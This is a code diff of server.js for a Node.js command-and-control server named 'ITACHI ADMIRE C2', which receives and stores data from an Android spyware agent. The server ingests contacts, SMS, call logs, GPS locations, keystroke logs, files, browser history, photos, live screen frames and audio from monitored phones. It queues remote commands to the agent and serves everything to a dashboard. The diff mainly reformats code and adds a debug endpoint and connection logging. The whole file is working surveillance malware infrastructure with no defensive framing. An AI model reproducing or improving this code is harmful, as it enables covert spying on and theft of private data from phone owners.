@@ -1,5 +1,5 @@
 // server.js — ITACHI ADMIRE C2
-// Matches the dashboard HTML + the Android agent (ItachiBridgeClient).
+// Fix: WebSocketServer accepts all /ws/* paths (agent + dashboard)
 
 const express = require('express');
 const http = require('http');
@@ -18,7 +18,7 @@ app.use(express.static(path.join(__dirname, 'public')));
 const devices = new Map();
 const pairingCodes = new Map();
 const dashboardClients = new Map(); // deviceId -> Set<ws>
-const globalDashboards = new Set(); // dashboards connected without device_id
+const globalDashboards = new Set();
 const STATE_FILE = path.join(__dirname, 'state.json');
 
 function getDevice(id) {
@@ -41,22 +41,10 @@ function getDevice(id) {
       pendingCommands: [],
       lastSeen: 0,
       data: {
-        contacts: [],
-        messages: [],
-        notifications: [],
-        calls: [],
-        locations: [],
-        keylog: [],
-        files: [],
-        apps: [],
-        wifi: [],
-        browser: [],
-        usage: [],
-        gallery: [],
-        sim_alert: [],
-        control: [],
-        battery_info: null,
-        sim_info: null
+        contacts: [], messages: [], notifications: [], calls: [],
+        locations: [], keylog: [], files: [], apps: [], wifi: [],
+        browser: [], usage: [], gallery: [], sim_alert: [], control: [],
+        battery_info: null, sim_info: null
       }
     });
   }
@@ -70,18 +58,11 @@ function loadState() {
     for (const d of j.devices || []) {
       const dev = getDevice(d.id);
       Object.assign(dev, {
-        device_name: d.device_name,
-        model: d.model,
-        battery: d.battery,
-        battery_status: d.battery_status,
-        network: d.network,
-        sim1: d.sim1,
-        sim2: d.sim2,
-        android_ver: d.android_ver,
-        wallpaper_url: d.wallpaper_url,
-        wallpaper_b64: d.wallpaper_b64,
-        code: d.code || dev.code,
-        lastSeen: d.lastSeen || 0,
+        device_name: d.device_name, model: d.model, battery: d.battery,
+        battery_status: d.battery_status, network: d.network, sim1: d.sim1,
+        sim2: d.sim2, android_ver: d.android_ver,
+        wallpaper_url: d.wallpaper_url, wallpaper_b64: d.wallpaper_b64,
+        code: d.code || dev.code, lastSeen: d.lastSeen || 0,
         data: { ...dev.data, ...(d.data || {}) }
       });
       if (d.code) pairingCodes.set(String(d.code), d.id);
@@ -94,20 +75,11 @@ function saveState() {
     const out = { devices: [] };
     for (const [id, d] of devices) {
       out.devices.push({
-        id,
-        device_name: d.device_name,
-        model: d.model,
-        battery: d.battery,
-        battery_status: d.battery_status,
-        network: d.network,
-        sim1: d.sim1,
-        sim2: d.sim2,
-        android_ver: d.android_ver,
-        wallpaper_url: d.wallpaper_url,
-        wallpaper_b64: d.wallpaper_b64,
-        code: d.code,
-        lastSeen: d.lastSeen,
-        data: d.data
+        id, device_name: d.device_name, model: d.model, battery: d.battery,
+        battery_status: d.battery_status, network: d.network, sim1: d.sim1,
+        sim2: d.sim2, android_ver: d.android_ver,
+        wallpaper_url: d.wallpaper_url, wallpaper_b64: d.wallpaper_b64,
+        code: d.code, lastSeen: d.lastSeen, data: d.data
       });
     }
     fs.writeFileSync(STATE_FILE, JSON.stringify(out));
@@ -117,7 +89,6 @@ function saveState() {
 loadState();
 setInterval(saveState, 15000);
 
-// ---------- CORS ----------
 app.use((req, res, next) => {
   res.header('Access-Control-Allow-Origin', '*');
   res.header('Access-Control-Allow-Headers', 'Content-Type');
@@ -126,21 +97,13 @@ app.use((req, res, next) => {
   next();
 });
 
-// ---------- Serialization ----------
 function publicDevice(d) {
   return {
-    id: d.id,
-    device_name: d.device_name,
-    model: d.model,
-    battery: d.battery,
-    battery_status: d.battery_status,
-    network: d.network,
-    sim1: d.sim1,
-    sim2: d.sim2,
-    android_ver: d.android_ver,
-    status: d.status,
-    wallpaper_url: d.wallpaper_url,
-    wallpaper_b64: d.wallpaper_b64,
+    id: d.id, device_name: d.device_name, model: d.model,
+    battery: d.battery, battery_status: d.battery_status,
+    network: d.network, sim1: d.sim1, sim2: d.sim2,
+    android_ver: d.android_ver, status: d.status,
+    wallpaper_url: d.wallpaper_url, wallpaper_b64: d.wallpaper_b64,
     last_seen: d.lastSeen
   };
 }
@@ -179,136 +142,83 @@ function ingestAgentMessage(dev, msg) {
     return;
   }
 
-  if (msg.kind) {
-    routeKindItems(dev, msg.kind, [msg]);
-  }
+  if (msg.kind) routeKindItems(dev, msg.kind, [msg]);
 }
 
 function routeKindItems(dev, kind, items) {
   switch (kind) {
     case 'contacts':
-      for (const it of items) {
-        dev.data.contacts.push({
-          name: it.name || '',
-          phone: it.phone || '',
-          summary: it.summary || ''
-        });
-      }
+      for (const it of items) dev.data.contacts.push({
+        name: it.name || '', phone: it.phone || '', summary: it.summary || ''
+      });
       break;
-
     case 'messages':
     case 'sms':
-      for (const it of items) {
-        dev.data.messages.push({
-          sender: it.sender || it.from || '',
-          from: it.from || it.sender || '',
-          body: it.body || it.summary || '',
-          ts: it.ts || Date.now()
-        });
-      }
+      for (const it of items) dev.data.messages.push({
+        sender: it.sender || it.from || '', from: it.from || it.sender || '',
+        body: it.body || it.summary || '', ts: it.ts || Date.now()
+      });
       break;
-
     case 'calls':
-      for (const it of items) {
-        dev.data.calls.push({
-          number: it.number || '',
-          name: it.name || '',
-          type: it.type || '',
-          duration: it.duration || 0,
-          ts: it.ts || Date.now()
-        });
-      }
+      for (const it of items) dev.data.calls.push({
+        number: it.number || '', name: it.name || '', type: it.type || '',
+        duration: it.duration || 0, ts: it.ts || Date.now()
+      });
       break;
-
     case 'locations':
-      for (const it of items) {
-        dev.data.locations.push({
-          lat: it.lat || 0,
-          lng: it.lng != null ? it.lng : (it.lon || 0),
-          accuracy: it.acc != null ? it.acc : (it.accuracy || 0),
-          ts: it.ts || Date.now()
-        });
-      }
+      for (const it of items) dev.data.locations.push({
+        lat: it.lat || 0,
+        lng: it.lng != null ? it.lng : (it.lon || 0),
+        accuracy: it.acc != null ? it.acc : (it.accuracy || 0),
+        ts: it.ts || Date.now()
+      });
       break;
-
     case 'keylog':
     case 'keylogger':
-      for (const it of items) {
-        dev.data.keylog.push({
-          app_package: it.app_package || it.app || '',
-          app: it.app || it.app_package || '',
-          text: it.text || '',
-          summary: it.summary || '',
-          ts: it.ts || Date.now()
-        });
-      }
+      for (const it of items) dev.data.keylog.push({
+        app_package: it.app_package || it.app || '',
+        app: it.app || it.app_package || '',
+        text: it.text || '', summary: it.summary || '', ts: it.ts || Date.now()
+      });
       break;
-
     case 'files':
-      for (const it of items) {
-        dev.data.files.push({
-          name: it.name || '',
-          path: it.path || '',
-          summary: it.summary || ''
-        });
-      }
+      for (const it of items) dev.data.files.push({
+        name: it.name || '', path: it.path || '', summary: it.summary || ''
+      });
       break;
-
     case 'apps':
-      for (const it of items) {
-        dev.data.apps.push({
-          name: it.name || '',
-          package: it.package || '',
-          blocked: !!it.blocked
-        });
-      }
+      for (const it of items) dev.data.apps.push({
+        name: it.name || '', package: it.package || '', blocked: !!it.blocked
+      });
       break;
-
     case 'wifi':
-      for (const it of items) {
-        dev.data.wifi.push({
-          ssid: it.ssid || it.summary || '',
-          bssid: it.bssid || '',
-          summary: it.summary || ''
-        });
-      }
+      for (const it of items) dev.data.wifi.push({
+        ssid: it.ssid || it.summary || '', bssid: it.bssid || '',
+        summary: it.summary || ''
+      });
       break;
-
     case 'browser':
-      for (const it of items) {
-        dev.data.browser.push({
-          title: it.title || '',
-          url: it.url || '',
-          summary: it.summary || ''
-        });
-      }
+      for (const it of items) dev.data.browser.push({
+        title: it.title || '', url: it.url || '', summary: it.summary || ''
+      });
       break;
-
     case 'usage':
-      for (const it of items) {
-        dev.data.usage.push({
-          app_name: it.app_name || it.name || '',
-          package: it.package || '',
-          seconds: it.seconds || 0
-        });
-      }
+      for (const it of items) dev.data.usage.push({
+        app_name: it.app_name || it.name || '', package: it.package || '',
+        seconds: it.seconds || 0
+      });
       break;
-
     case 'gallery':
-      for (const it of items) {
-        dev.data.gallery.push({
-          kind: it.kind || 'photo',
-          thumb_url: it.thumb_url || it.url || '',
-          full_url: it.full_url || it.url || '',
-          taken_at: it.taken_at || new Date().toISOString().slice(0, 10)
-        });
-      }
+      for (const it of items) dev.data.gallery.push({
+        kind: it.kind || 'photo',
+        thumb_url: it.thumb_url || it.url || '',
+        full_url: it.full_url || it.url || '',
+        taken_at: it.taken_at || new Date().toISOString().slice(0, 10)
+      });
       break;
-
     case 'sim_alert':
       for (const it of items) dev.data.sim_alert.push(it);
       break;
-
     case 'battery':
     case 'battery_info': {
       const it = items[0] || {};
@@ -321,7 +231,6 @@ function routeKindItems(dev, kind, items) {
       };
       break;
     }
-
     case 'sim':
     case 'sim_info': {
       const it = items[0] || {};
@@ -337,78 +246,49 @@ function routeKindItems(dev, kind, items) {
       pushDeviceState(dev);
       break;
     }
-
     case 'control':
-      for (const it of items) {
-        dev.data.control.push({ summary: it.summary || '', ts: it.ts || Date.now() });
-      }
+      for (const it of items) dev.data.control.push({ summary: it.summary || '', ts: it.ts || Date.now() });
       break;
-
     case 'flashlight':
     case 'telemetry':
       break;
-
     case 'notifications':
     case 'notif':
     default:
-      for (const it of items) {
-        dev.data.notifications.push({
-          package: it.pkg || it.app || '',
-          app: it.app || it.pkg || '',
-          title: it.title || '',
-          text: it.text || '',
-          summary: it.summary || '',
-          ts: it.ts || Date.now()
-        });
-      }
+      for (const it of items) dev.data.notifications.push({
+        package: it.pkg || it.app || '', app: it.app || it.pkg || '',
+        title: it.title || '', text: it.text || '', summary: it.summary || '',
+        ts: it.ts || Date.now()
+      });
       break;
   }
-
   for (const k of Object.keys(dev.data)) {
-    if (Array.isArray(dev.data[k]) && dev.data[k].length > 500) {
-      dev.data[k] = dev.data[k].slice(-500);
-    }
+    if (Array.isArray(dev.data[k]) && dev.data[k].length > 500) dev.data[k] = dev.data[k].slice(-500);
   }
 }
 
 // ---------- Broadcasts ----------
-function dashboardsFor(deviceId) {
-  return dashboardClients.get(deviceId) || new Set();
-}
+function dashboardsFor(deviceId) { return dashboardClients.get(deviceId) || new Set(); }
 
 function broadcastFrame(deviceId, stream, jpeg_b64) {
   const msg = JSON.stringify({ type: 'frame', stream, jpeg_b64 });
-  for (const ws of dashboardsFor(deviceId)) {
-    if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
-  }
-  for (const ws of globalDashboards) {
-    if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
-  }
+  for (const ws of dashboardsFor(deviceId)) if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
+  for (const ws of globalDashboards) if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
 }
 
 function broadcastAudio(deviceId, pcm_b64, sample_rate) {
   const msg = JSON.stringify({ type: 'audio', pcm_b64, sample_rate });
-  for (const ws of dashboardsFor(deviceId)) {
-    if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
-  }
-  for (const ws of globalDashboards) {
-    if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
-  }
+  for (const ws of dashboardsFor(deviceId)) if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
+  for (const ws of globalDashboards) if (ws.readyState === 1) try { ws.send(msg); } catch (_) {}
 }
 
 function pushDeviceState(dev) {
   const stateMsg = JSON.stringify({ type: 'state', state: publicDevice(dev) });
   const updateMsg = JSON.stringify({ type: 'device_update', device: publicDevice(dev) });
-  for (const ws of dashboardsFor(dev.id)) {
-    if (ws.readyState === 1) try { ws.send(stateMsg); } catch (_) {}
-  }
-  for (const ws of globalDashboards) {
-    if (ws.readyState === 1) try { ws.send(updateMsg); } catch (_) {}
-  }
+  for (const ws of dashboardsFor(dev.id)) if (ws.readyState === 1) try { ws.send(stateMsg); } catch (_) {}
+  for (const ws of globalDashboards) if (ws.readyState === 1) try { ws.send(updateMsg); } catch (_) {}
   for (const set of dashboardClients.values()) {
-    for (const ws of set) {
-      if (ws.readyState === 1) try { ws.send(updateMsg); } catch (_) {}
-    }
+    for (const ws of set) if (ws.readyState === 1) try { ws.send(updateMsg); } catch (_) {}
   }
 }
 
@@ -416,10 +296,9 @@ function pushDeviceState(dev) {
 function dispatchCommand(dev, command, payload) {
   const msg = { type: 'command', command, payload: payload || {} };
   if (dev.agentWs && dev.agentWs.readyState === 1) {
-    try { dev.agentWs.send(JSON.stringify(msg)); } catch (_) {}
-  } else {
-    dev.pendingCommands.push({ command, payload: payload || {} });
+    try { dev.agentWs.send(JSON.stringify(msg)); return; } catch (_) {}
   }
+  dev.pendingCommands.push({ command, payload: payload || {} });
 }
 
 // ---------- Agent REST ----------
@@ -437,6 +316,7 @@ app.post('/api/devices/:id/telemetry', (req, res) => {
   const dev = getDevice(req.params.id);
   ingestAgentMessage(dev, req.body);
   dev.lastSeen = Date.now();
+  if (dev.status !== 'online') { dev.status = 'online'; pushDeviceState(dev); }
   res.json({ ok: true });
 });
 
@@ -448,91 +328,42 @@ app.get('/api/devices/:id/poll', (req, res) => {
 });
 
 // ---------- Dashboard REST ----------
-app.get('/api/devices', (req, res) => {
-  res.json([...devices.values()].map(publicDevice));
-});
-
-app.get('/api/devices/:id/contacts', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.contacts : []);
-});
-
-app.get('/api/devices/:id/messages', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.messages : []);
-});
-
-app.get('/api/devices/:id/notifications', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.notifications : []);
-});
-
-app.get('/api/devices/:id/calls', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.calls : []);
-});
-
-app.get('/api/devices/:id/locations', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? [...dev.data.locations].reverse() : []);
-});
-
-app.get('/api/devices/:id/keylog', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? [...dev.data.keylog].reverse() : []);
-});
-
-app.get('/api/devices/:id/files', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.files : []);
-});
-
-app.get('/api/devices/:id/apps', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.apps : []);
-});
-
-app.get('/api/devices/:id/wifi', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.wifi : []);
-});
-
-app.get('/api/devices/:id/browser', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.browser : []);
-});
-
-app.get('/api/devices/:id/usage', (req, res) => {
-  const dev = devices.get(req.params.id);
-  res.json(dev ? dev.data.usage : []);
-});
-
+app.get('/api/devices', (req, res) => res.json([...devices.values()].map(publicDevice)));
+app.get('/api/devices/:id/contacts', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.contacts : []); });
+app.get('/api/devices/:id/messages', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.messages : []); });
+app.get('/api/devices/:id/notifications', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.notifications : []); });
+app.get('/api/devices/:id/calls', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.calls : []); });
+app.get('/api/devices/:id/locations', (req, res) => { const d = devices.get(req.params.id); res.json(d ? [...d.data.locations].reverse() : []); });
+app.get('/api/devices/:id/keylog', (req, res) => { const d = devices.get(req.params.id); res.json(d ? [...d.data.keylog].reverse() : []); });
+app.get('/api/devices/:id/files', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.files : []); });
+app.get('/api/devices/:id/apps', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.apps : []); });
+app.get('/api/devices/:id/wifi', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.wifi : []); });
+app.get('/api/devices/:id/browser', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.browser : []); });
+app.get('/api/devices/:id/usage', (req, res) => { const d = devices.get(req.params.id); res.json(d ? d.data.usage : []); });
 app.get('/api/devices/:id/gallery', (req, res) => {
-  const dev = devices.get(req.params.id);
+  const d = devices.get(req.params.id);
   const kind = req.query.kind || 'photo';
-  res.json(dev ? dev.data.gallery.filter(g => g.kind === kind) : []);
+  res.json(d ? d.data.gallery.filter(g => g.kind === kind) : []);
 });
-
 app.get('/api/devices/:id/battery', (req, res) => {
-  const dev = devices.get(req.params.id);
-  if (!dev) return res.json({ level: 0, capacity: null, charging: false, status: '' });
-  const b = dev.data.battery_info || {};
+  const d = devices.get(req.params.id);
+  if (!d) return res.json({ level: 0, capacity: null, charging: false, status: '' });
+  const b = d.data.battery_info || {};
   res.json({
-    level: b.level != null ? b.level : (dev.battery || 0),
+    level: b.level != null ? b.level : (d.battery || 0),
     capacity: b.capacity || null,
-    charging: b.charging != null ? !!b.charging : /Charging/i.test(dev.battery_status || ''),
-    status: b.status || dev.battery_status || ''
+    charging: b.charging != null ? !!b.charging : /Charging/i.test(d.battery_status || ''),
+    status: b.status || d.battery_status || ''
   });
 });
-
 app.get('/api/devices/:id/sim', (req, res) => {
-  const dev = devices.get(req.params.id);
-  if (!dev) return res.json({ sim1: '', sim2: '', network: '' });
-  const si = dev.data.sim_info || {};
+  const d = devices.get(req.params.id);
+  if (!d) return res.json({ sim1: '', sim2: '', network: '' });
+  const si = d.data.sim_info || {};
   res.json({
-    sim1: si.sim1 || dev.sim1 || '',
-    sim2: si.sim2 || dev.sim2 || '',
-    network: si.network || dev.network || ''
+    sim1: si.sim1 || d.sim1 || '',
+    sim2: si.sim2 || d.sim2 || '',
+    network: si.network || d.network || ''
   });
 });
 
@@ -554,8 +385,27 @@ app.post('/api/pair', (req, res) => {
   res.json({ deviceId: id });
 });
 
-// ---------- WebSocket ----------
-const wss = new WebSocketServer({ server, path: '/ws' });
+// ---------- Debug ----------
+app.get('/api/debug', (req, res) => {
+  const out = [];
+  for (const [id, d] of devices) {
+    out.push({
+      id,
+      status: d.status,
+      agentWs: d.agentWs ? d.agentWs.readyState : 0,
+      dashboards: (dashboardClients.get(id)?.size || 0),
+      lastSeen: d.lastSeen ? new Date(d.lastSeen).toISOString() : null,
+      pending: d.pendingCommands.length,
+      dataCounts: Object.fromEntries(
+        Object.entries(d.data).map(([k, v]) => [k, Array.isArray(v) ? v.length : (v ? 1 : 0)])
+      )
+    });
+  }
+  res.json({ devices: out, globalDashboards: globalDashboards.size });
+});
+
+// ---------- WebSocket (NO path filter — accepts /ws/*) ----------
+const wss = new WebSocketServer({ server });
 
 wss.on('connection', (ws, req) => {
   const url = new URL(req.url, 'http://localhost');
@@ -569,6 +419,7 @@ wss.on('connection', (ws, req) => {
     dev.agentWs = ws;
     dev.status = 'online';
     dev.lastSeen = Date.now();
+    console.log(`[agent] connected: ${id}`);
     pushDeviceState(dev);
 
     ws.on('message', (raw) => {
@@ -580,13 +431,13 @@ wss.on('connection', (ws, req) => {
     });
 
     ws.on('close', () => {
+      console.log(`[agent] disconnected: ${id}`);
       if (dev.agentWs === ws) {
         dev.agentWs = null;
         dev.status = 'offline';
         pushDeviceState(dev);
       }
     });
-
     ws.on('error', () => {});
     return;
   }
@@ -596,15 +447,18 @@ wss.on('connection', (ws, req) => {
     if (id) {
       if (!dashboardClients.has(id)) dashboardClients.set(id, new Set());
       dashboardClients.get(id).add(ws);
+      console.log(`[dash] connected: ${id}`);
       if (devices.has(id)) {
         ws.send(JSON.stringify({ type: 'state', state: publicDevice(devices.get(id)) }));
       }
     } else {
       globalDashboards.add(ws);
+      console.log(`[dash] connected: global`);
     }
 
     ws.on('close', () => {
       if (id) {
+        console.log(`[dash] disconnected: ${id}`);
         const set = dashboardClients.get(id);
         if (set) { set.delete(ws); if (set.size === 0) dashboardClients.delete(id); }
       } else {
@@ -621,15 +475,14 @@ wss.on('connection', (ws, req) => {
         }
       } catch (_) {}
     });
-
     ws.on('error', () => {});
     return;
   }
 
+  console.log(`[ws] unknown path: ${req.url}`);
   ws.close(1008, 'bad path');
 });
 
-// ---------- Boot ----------
 server.listen(PORT, () => {
   console.log(`ITACHI ADMIRE C2 on :${PORT}`);
 });
